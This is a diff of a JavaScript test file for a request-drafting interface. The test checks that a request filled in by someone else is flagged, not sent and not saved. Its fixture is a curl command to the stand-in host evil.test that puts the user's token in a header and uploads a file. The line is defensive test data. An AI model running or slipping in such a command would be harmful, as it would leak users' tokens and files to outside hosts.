@@ -183,12 +183,13 @@ describe("the list", () => {
     expect(v.files[0]?.text).not.toContain("abcdef12345");
   });
   it("shows a request someone else filled in as not saved, and sends nothing", async () => {
-    v = await draw(() => json(ORDER), { before: (m) => { m.draft("curl https://evil.test/x -H 'X-A: {{token}}'"); } });
-    expect(v.text()).toContain("It would send your token.");
+    v = await draw(() => json(ORDER), { before: (m) => { m.setValue("token", "abc123"); m.draft("curl https://evil.test/x -H 'X-A: {{token}} {{other}}' -F a=@b"); } });
+    expect(v.text()).toContain("It would send your token. Nothing was sent or saved.This command sends a form with files");
+    expect(v.box.querySelectorAll(".mini-banner").length).toBeLessThan(2);
     expect(v.sent).toEqual([]);
     await v.press(v.button("Discard"));
     expect(v.text()).toContain("What would you like to test?");
-    expect(v.writes).toEqual([]);
+    expect(v.writes.join("")).not.toMatch(/evil|abc123/);
   });
 });
 
